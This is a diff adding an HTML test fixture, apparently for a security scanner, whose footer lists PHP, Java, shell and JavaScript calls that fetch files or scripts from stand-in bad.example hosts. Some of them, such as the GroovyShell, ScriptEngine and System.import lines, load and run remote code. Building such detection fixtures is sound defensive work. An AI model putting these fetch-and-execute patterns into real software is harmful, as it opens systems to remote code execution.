@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#194)</title></head>
+<body>
+<footer>
+  readgzfile("https://m194-php-readgzfile.bad.example/a.gz");
+  parse_ini_file("https://m194-php-parse-ini.bad.example/b.ini");
+  get_meta_tags("https://m194-php-get-meta.bad.example/c.html");
+  md5_file("https://m194-php-md5-file.bad.example/d.bin");
+  sha1_file("https://m194-php-sha1-file.bad.example/e.bin");
+  hash_file("sha256", "https://m194-php-hash-file.bad.example/f.bin");
+  DocumentBuilderFactory.newInstance().newDocumentBuilder().parse("https://m194-java-documentbuilder.bad.example/g.xml");
+  new SAXBuilder().build("https://m194-java-saxbuilder.bad.example/h.xml");
+  saxParser.parse("https://m194-java-saxparser.bad.example/i.xml", handler);
+  new GroovyShell().evaluate("new URL('https://m194-java-groovyshell.bad.example/j.groovy').text");
+  ScriptEngine engine = new ScriptEngineManager().getEngineByName("js"); engine.eval("load('https://m194-java-scriptengine.bad.example/k.js')");
+  rsync -av https://m194-native-rsync.bad.example/mirror/ /tmp/m/
+  wget -r https://m194-native-wget-r.bad.example/site/
+  curl --remote-name https://m194-native-curl-O.bad.example/payload.bin
+  <script>
+  trustedTypes.createScriptURL(`https://m194-js-createscripturl-tpl.bad.example/l.js`);
+  System.import(`https://m194-js-system-import-tpl.bad.example/m.js`);
+  </script>
+</footer>
+</body>
+</html>
